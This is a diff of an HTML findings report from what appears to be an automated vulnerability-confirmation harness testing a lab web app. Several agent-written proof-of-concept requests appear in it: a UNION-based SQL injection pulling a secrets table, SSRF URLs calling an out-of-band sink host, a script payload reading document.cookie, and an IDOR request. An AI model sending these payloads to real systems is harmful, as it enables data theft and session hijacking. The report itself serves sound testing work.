@@ -2,7 +2,7 @@
 <html lang="en">
 <head>
 <meta charset="utf-8">
-<meta http-equiv="Content-Security-Policy" content="default-src &#39;none&#39;; style-src &#39;sha256-fFUoKGCfC0ELt9pyUNwk9dUBbBRdptCqPIxx3zQohrk=&#39;; img-src data:; font-src data:; base-uri &#39;none&#39;; form-action &#39;none&#39;">
+<meta http-equiv="Content-Security-Policy" content="default-src &#39;none&#39;; style-src &#39;sha256-UbaSgf6/Er9zJa8W&#43;z/cYOFRvMuX&#43;Reyzhv1BJo/Wb4=&#39;; img-src data:; font-src data:; base-uri &#39;none&#39;; form-action &#39;none&#39;">
 <meta name="referrer" content="no-referrer">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <meta name="color-scheme" content="dark light">
@@ -217,6 +217,7 @@ table.grid td.name.known { white-space: nowrap; overflow-wrap: normal; min-width
 .ft .c-n { text-align: right; font-family: var(--zt-font-mono); font-variant-numeric: tabular-nums; }
 .ft .c-n { color: var(--zt-text-muted); }
 .ft .c-route, .ft .c-o { font-family: var(--zt-font-mono); }
+.ft .c-route.poc { color: var(--zt-text-faint); }
 .ft .c-why { color: var(--zt-text-muted); }
 .ft .head > span { font-family: var(--zt-font-mono); font-size: 12px; line-height: 1; letter-spacing: 0.04em; font-weight: 500; text-transform: uppercase; }
 @media (max-width: 1000px) {
@@ -299,9 +300,9 @@ footer.f p + p { margin-top: 8px; }
   <div class="ft">
     <div class="row head" aria-hidden="true"><span class="c-v">Verdict</span><span class="c-n">#</span><span class="c-cls">Class</span><span class="c-route">Route</span><span class="c-o">Proven by</span><span class="c-why">Why</span></div>
     <details class="confirmed">
-      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>001</span><span class="c-cls"><span class="vh">Class: </span>injection</span><span class="c-route empty"><span class="vh">Route: </span>—</span><span class="c-o"><span class="vh">Proven by: </span>canary</span><span class="c-why"><span class="vh">Why: </span>canary planted as row in the secrets table (SQL injection target) surfaced in the response to PoC request 1</span></summary>
+      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>001</span><span class="c-cls"><span class="vh">Class: </span>injection</span><span class="c-route poc"><span class="vh">Route, taken from the PoC request; the candidate gave none: </span>/items</span><span class="c-o"><span class="vh">Proven by: </span>canary</span><span class="c-why"><span class="vh">Why: </span>canary planted as row in the secrets table (SQL injection target) surfaced in the response to PoC request 1</span></summary>
       <div class="fbody"><h3 class="title">SQL Injection in /items endpoint allows exfiltration of secrets table</h3>
-        <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261214-063740-2560-001</dd></div><div><dt class="lab">Severity</dt><dd>high</dd></div><div><dt class="lab">CWE</dt><dd>CWE-89</dd></div><div><dt class="lab">Source location</dt><dd>app/app.py:115</dd></div><div><dt class="lab">Specialist</dt><dd>injection</dd></div><div><dt class="lab">PoC file</dt><dd>pocs/20261214-063740-2560-001.json</dd></div><div><dt class="lab">Submitted request</dt><dd>GET /items?id=0%20UNION%20SELECT%20value%20FROM%20secrets</dd></div></dl>
+        <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261214-063740-2560-001</dd></div><div><dt class="lab">Severity</dt><dd>high</dd></div><div><dt class="lab">CWE</dt><dd>CWE-89</dd></div><div><dt class="lab">Source location</dt><dd>app/app.py:115</dd></div><div><dt class="lab">Specialist</dt><dd>injection</dd></div><div><dt class="lab">PoC file</dt><dd>pocs/20261214-063740-2560-001.json</dd></div><div><dt class="lab">Route</dt><dd>GET /items · taken from the PoC request</dd></div></dl>
         <h4 class="lab sub-h">Oracle evidence</h4>
         <div class="scroll"><table class="grid flow evid">
           <thead><tr><th class="lab">Oracle</th><th class="lab">Description</th><th class="lab">proxy_log_ref</th></tr></thead>
@@ -327,9 +328,9 @@ items: TOKEN-06</pre></figure></div>
       </div>
     </details>
     <details class="confirmed">
-      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>002</span><span class="c-cls"><span class="vh">Class: </span>ssrf</span><span class="c-route empty"><span class="vh">Route: </span>—</span><span class="c-o"><span class="vh">Proven by: </span>oob</span><span class="c-why"><span class="vh">Why: </span>target called back over http on confirm-time token TOKEN-03 (substituted into the PoC for the agent&#39;s token): sink record 3: GET &#34;/TOKEN-03&#34; Host &#34;zt-oob:8081&#34; from 172.24.0.3</span></summary>
+      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>002</span><span class="c-cls"><span class="vh">Class: </span>ssrf</span><span class="c-route poc"><span class="vh">Route, taken from the PoC request; the candidate gave none: </span>/fetch</span><span class="c-o"><span class="vh">Proven by: </span>oob</span><span class="c-why"><span class="vh">Why: </span>target called back over http on confirm-time token TOKEN-03 (substituted into the PoC for the agent&#39;s token): sink record 3: GET &#34;/TOKEN-03&#34; Host &#34;zt-oob:8081&#34; from 172.24.0.3</span></summary>
       <div class="fbody"><h3 class="title">Unrestricted URL fetch leads to server-side request forgery</h3>
-        <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261214-063740-2560-002</dd></div><div><dt class="lab">Severity</dt><dd>high</dd></div><div><dt class="lab">CWE</dt><dd>CWE-918</dd></div><div><dt class="lab">Source location</dt><dd>app/app.py:190</dd></div><div><dt class="lab">Specialist</dt><dd>ssrf</dd></div><div><dt class="lab">PoC file</dt><dd>pocs/20261214-063740-2560-002.json</dd></div><div><dt class="lab">Submitted request</dt><dd>GET /fetch?url=http://zt-oob:8081/TOKEN-01</dd></div></dl>
+        <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261214-063740-2560-002</dd></div><div><dt class="lab">Severity</dt><dd>high</dd></div><div><dt class="lab">CWE</dt><dd>CWE-918</dd></div><div><dt class="lab">Source location</dt><dd>app/app.py:190</dd></div><div><dt class="lab">Specialist</dt><dd>ssrf</dd></div><div><dt class="lab">PoC file</dt><dd>pocs/20261214-063740-2560-002.json</dd></div><div><dt class="lab">Route</dt><dd>GET /fetch · taken from the PoC request</dd></div></dl>
         <h4 class="lab sub-h">Oracle evidence</h4>
         <div class="scroll"><table class="grid flow evid">
           <thead><tr><th class="lab">Oracle</th><th class="lab">Description</th><th class="lab">proxy_log_ref</th></tr></thead>
@@ -338,7 +339,7 @@ items: TOKEN-06</pre></figure></div>
         <h4 class="lab sub-h">Evidence exchanges</h4>
         <div class="pg" id="ev-002-1">
           <p class="cap">Evidence 1 · oob</p>
-          <div class="panes"><figure class="pane"><figcaption><span class="lab">Request</span><span class="aside">sent by the oracle</span></figcaption><pre>GET /fetch?url=http://zt-oob:8081/TOKEN-03</pre></figure><figure class="pane"><figcaption><span class="lab">Response</span><span class="lab warn">Untrusted</span></figcaption><p class="none">no response recorded</p></figure></div>
+          <div class="panes"><figure class="pane"><figcaption><span class="lab">Request</span><span class="aside">sent by the oracle</span></figcaption><pre>GET /fetch?url=http://zt-oob:8081/TOKEN-03</pre></figure><figure class="pane"><figcaption><span class="lab">Response</span><span class="lab warn">Untrusted</span></figcaption><p class="none">Not a response: after this request the target called the out-of-band sink, which recorded the callback. That record is the evidence.</p></figure></div>
         </div>
         <h4 class="lab sub-h">PoC requests</h4>
         <div class="panes"><figure class="pane"><figcaption><span class="lab">PoC request 1 of 1</span><span class="lab agent">Agent-written</span></figcaption><pre>GET /fetch?url=http://zt-oob:8081/TOKEN-01</pre></figure></div>
@@ -351,7 +352,7 @@ items: TOKEN-06</pre></figure></div>
     <details class="confirmed">
       <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>003</span><span class="c-cls"><span class="vh">Class: </span>ssrf</span><span class="c-route"><span class="vh">Route: </span>/fetch</span><span class="c-o"><span class="vh">Proven by: </span>oob</span><span class="c-why"><span class="vh">Why: </span>target called back over http on confirm-time token TOKEN-04 (substituted into the PoC for the agent&#39;s token): sink record 4: GET &#34;/TOKEN-04&#34; Host &#34;zt-oob:8081&#34; from 172.24.0.3</span></summary>
       <div class="fbody"><h3 class="title">Server-Side Request Forgery via /fetch endpoint</h3>
-        <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261214-063740-2560-003</dd></div><div><dt class="lab">Severity</dt><dd>high</dd></div><div><dt class="lab">CWE</dt><dd>CWE-918</dd></div><div><dt class="lab">Source location</dt><dd><span class="empty">—</span></dd></div><div><dt class="lab">Specialist</dt><dd>ssrf</dd></div><div><dt class="lab">PoC file</dt><dd>pocs/20261214-063740-2560-003.json</dd></div><div><dt class="lab">Submitted request</dt><dd>/fetch</dd></div></dl>
+        <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261214-063740-2560-003</dd></div><div><dt class="lab">Severity</dt><dd>high</dd></div><div><dt class="lab">CWE</dt><dd>CWE-918</dd></div><div><dt class="lab">Source location</dt><dd><span class="empty">—</span></dd></div><div><dt class="lab">Specialist</dt><dd>ssrf</dd></div><div><dt class="lab">PoC file</dt><dd>pocs/20261214-063740-2560-003.json</dd></div><div><dt class="lab">Submitted route</dt><dd>/fetch</dd></div></dl>
         <h4 class="lab sub-h">Oracle evidence</h4>
         <div class="scroll"><table class="grid flow evid">
           <thead><tr><th class="lab">Oracle</th><th class="lab">Description</th><th class="lab">proxy_log_ref</th></tr></thead>
@@ -360,7 +361,7 @@ items: TOKEN-06</pre></figure></div>
         <h4 class="lab sub-h">Evidence exchanges</h4>
         <div class="pg" id="ev-003-1">
           <p class="cap">Evidence 1 · oob</p>
-          <div class="panes"><figure class="pane"><figcaption><span class="lab">Request</span><span class="aside">sent by the oracle</span></figcaption><pre>GET /fetch?url=http://zt-oob:8081/TOKEN-04</pre></figure><figure class="pane"><figcaption><span class="lab">Response</span><span class="lab warn">Untrusted</span></figcaption><p class="none">no response recorded</p></figure></div>
+          <div class="panes"><figure class="pane"><figcaption><span class="lab">Request</span><span class="aside">sent by the oracle</span></figcaption><pre>GET /fetch?url=http://zt-oob:8081/TOKEN-04</pre></figure><figure class="pane"><figcaption><span class="lab">Response</span><span class="lab warn">Untrusted</span></figcaption><p class="none">Not a response: after this request the target called the out-of-band sink, which recorded the callback. That record is the evidence.</p></figure></div>
         </div>
         <h4 class="lab sub-h">PoC requests</h4>
         <div class="panes"><figure class="pane"><figcaption><span class="lab">PoC request 1 of 1</span><span class="lab agent">Agent-written</span></figcaption><pre>GET /fetch?url=http://zt-oob:8081/TOKEN-02</pre></figure></div>
@@ -373,7 +374,7 @@ items: TOKEN-06</pre></figure></div>
     <details class="confirmed">
       <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>004</span><span class="c-cls"><span class="vh">Class: </span>ssti</span><span class="c-route"><span class="vh">Route: </span>/render</span><span class="c-o"><span class="vh">Proven by: </span>canary</span><span class="c-why"><span class="vh">Why: </span>canary planted as file &#34;/tmp/zt_ssti_flag.txt&#34; in service &#34;web&#34; surfaced in the response to PoC request 1</span></summary>
       <div class="fbody"><h3 class="title">Server-Side Template Injection via /render endpoint</h3>
-        <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261214-063740-2560-004</dd></div><div><dt class="lab">Severity</dt><dd>high</dd></div><div><dt class="lab">CWE</dt><dd>CWE-94</dd></div><div><dt class="lab">Source location</dt><dd><span class="empty">—</span></dd></div><div><dt class="lab">Specialist</dt><dd>ssti</dd></div><div><dt class="lab">PoC file</dt><dd>pocs/20261214-063740-2560-004.json</dd></div><div><dt class="lab">Submitted request</dt><dd>/render</dd></div></dl>
+        <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261214-063740-2560-004</dd></div><div><dt class="lab">Severity</dt><dd>high</dd></div><div><dt class="lab">CWE</dt><dd>CWE-94</dd></div><div><dt class="lab">Source location</dt><dd><span class="empty">—</span></dd></div><div><dt class="lab">Specialist</dt><dd>ssti</dd></div><div><dt class="lab">PoC file</dt><dd>pocs/20261214-063740-2560-004.json</dd></div><div><dt class="lab">Submitted route</dt><dd>/render</dd></div></dl>
         <h4 class="lab sub-h">Oracle evidence</h4>
         <div class="scroll"><table class="grid flow evid">
           <thead><tr><th class="lab">Oracle</th><th class="lab">Description</th><th class="lab">proxy_log_ref</th></tr></thead>
@@ -399,9 +400,9 @@ Hello, TOKEN-08!</pre></figure></div>
       </div>
     </details>
     <details class="confirmed">
-      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>005</span><span class="c-cls"><span class="vh">Class: </span>xss</span><span class="c-route empty"><span class="vh">Route: </span>—</span><span class="c-o"><span class="vh">Proven by: </span>browser</span><span class="c-why"><span class="vh">Why: </span>the probe fired from the target origin http://zt-target:8080 with the zt_canary cookie in its payload; visited as victim &#34;victim&#34; (logged in by the oracle; session verified by GET /inbox); the request below is the GET the browser sent (the agent&#39;s method, body and headers are never sent)</span></summary>
+      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>005</span><span class="c-cls"><span class="vh">Class: </span>xss</span><span class="c-route poc"><span class="vh">Route, taken from the PoC request; the candidate gave none: </span>/reflect</span><span class="c-o"><span class="vh">Proven by: </span>browser</span><span class="c-why"><span class="vh">Why: </span>the probe fired from the target origin http://zt-target:8080 with the zt_canary cookie in its payload; visited as victim &#34;victim&#34; (logged in by the oracle; session verified by GET /inbox); the request below is the GET the browser sent (the agent&#39;s method, body and headers are never sent)</span></summary>
       <div class="fbody"><h3 class="title">Reflected XSS in /reflect endpoint</h3>
-        <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261214-063740-2560-005</dd></div><div><dt class="lab">Severity</dt><dd>high</dd></div><div><dt class="lab">CWE</dt><dd>CWE-79</dd></div><div><dt class="lab">Source location</dt><dd><span class="empty">—</span></dd></div><div><dt class="lab">Specialist</dt><dd>xss</dd></div><div><dt class="lab">PoC file</dt><dd>pocs/20261214-063740-2560-005.json</dd></div><div><dt class="lab">Submitted request</dt><dd>GET /reflect?q=%3Cscript%3Etry%7Bwindow.__zt_xss_probe(String(document.cookie))%7Dcatch(e)%7B%7D%3C%2Fscript%3E</dd></div></dl>
+        <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261214-063740-2560-005</dd></div><div><dt class="lab">Severity</dt><dd>high</dd></div><div><dt class="lab">CWE</dt><dd>CWE-79</dd></div><div><dt class="lab">Source location</dt><dd><span class="empty">—</span></dd></div><div><dt class="lab">Specialist</dt><dd>xss</dd></div><div><dt class="lab">PoC file</dt><dd>pocs/20261214-063740-2560-005.json</dd></div><div><dt class="lab">Route</dt><dd>GET /reflect · taken from the PoC request</dd></div></dl>
         <h4 class="lab sub-h">Oracle evidence</h4>
         <div class="scroll"><table class="grid flow evid">
           <thead><tr><th class="lab">Oracle</th><th class="lab">Description</th><th class="lab">proxy_log_ref</th></tr></thead>
@@ -410,7 +411,7 @@ Hello, TOKEN-08!</pre></figure></div>
         <h4 class="lab sub-h">Evidence exchanges</h4>
         <div class="pg" id="ev-005-1">
           <p class="cap">Evidence 1 · browser</p>
-          <div class="panes"><figure class="pane"><figcaption><span class="lab">Request</span><span class="aside">sent by the oracle</span></figcaption><pre>GET http://zt-target:8080/reflect?q=%3Cscript%3Etry%7Bwindow.__zt_xss_probe(String(document.cookie))%7Dcatch(e)%7B%7D%3C%2Fscript%3E</pre></figure><figure class="pane"><figcaption><span class="lab">Response</span><span class="lab warn">Untrusted</span></figcaption><p class="none">no response recorded</p></figure></div>
+          <div class="panes"><figure class="pane"><figcaption><span class="lab">Request</span><span class="aside">sent by the oracle</span></figcaption><pre>GET http://zt-target:8080/reflect?q=%3Cscript%3Etry%7Bwindow.__zt_xss_probe(String(document.cookie))%7Dcatch(e)%7B%7D%3C%2Fscript%3E</pre></figure><figure class="pane"><figcaption><span class="lab">Response</span><span class="lab warn">Untrusted</span></figcaption><p class="none">Not a response: the victim browser sent this request and ran the payload in the page it got back. That run is the evidence.</p></figure></div>
         </div>
         <h4 class="lab sub-h">PoC requests</h4>
         <div class="panes"><figure class="pane"><figcaption><span class="lab">PoC request 1 of 1</span><span class="lab agent">Agent-written</span></figcaption><pre>GET /reflect?q=%3Cscript%3Etry%7Bwindow.__zt_xss_probe(String(document.cookie))%7Dcatch(e)%7B%7D%3C%2Fscript%3E</pre></figure><figure class="pane"><figcaption><span class="lab">Victim request</span><span class="lab agent">Agent-written</span></figcaption><pre>GET /reflect?q=%3Cscript%3Etry%7Bwindow.__zt_xss_probe(String(document.cookie))%7Dcatch(e)%7B%7D%3C%2Fscript%3E</pre></figure></div>
@@ -421,7 +422,7 @@ Hello, TOKEN-08!</pre></figure></div>
     <details class="confirmed">
       <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>006</span><span class="c-cls"><span class="vh">Class: </span>authz</span><span class="c-route"><span class="vh">Route: </span>/api/notes/1</span><span class="c-o"><span class="vh">Proven by: </span>canary</span><span class="c-why"><span class="vh">Why: </span>canary planted as the admin&#39;s private note, id 1 (IDOR target) surfaced in the response to PoC request 1</span></summary>
       <div class="fbody"><h3 class="title">Insecure Direct Object Reference (IDOR) on /api/notes/{note_id}</h3>
-        <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261214-063740-2560-006</dd></div><div><dt class="lab">Severity</dt><dd>high</dd></div><div><dt class="lab">CWE</dt><dd>CWE-639</dd></div><div><dt class="lab">Source location</dt><dd><span class="empty">—</span></dd></div><div><dt class="lab">Specialist</dt><dd>authz</dd></div><div><dt class="lab">PoC file</dt><dd>pocs/20261214-063740-2560-006.json</dd></div><div><dt class="lab">Submitted request</dt><dd>/api/notes/1</dd></div></dl>
+        <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261214-063740-2560-006</dd></div><div><dt class="lab">Severity</dt><dd>high</dd></div><div><dt class="lab">CWE</dt><dd>CWE-639</dd></div><div><dt class="lab">Source location</dt><dd><span class="empty">—</span></dd></div><div><dt class="lab">Specialist</dt><dd>authz</dd></div><div><dt class="lab">PoC file</dt><dd>pocs/20261214-063740-2560-006.json</dd></div><div><dt class="lab">Submitted route</dt><dd>/api/notes/1</dd></div></dl>
         <h4 class="lab sub-h">Oracle evidence</h4>
         <div class="scroll"><table class="grid flow evid">
           <thead><tr><th class="lab">Oracle</th><th class="lab">Description</th><th class="lab">proxy_log_ref</th></tr></thead>
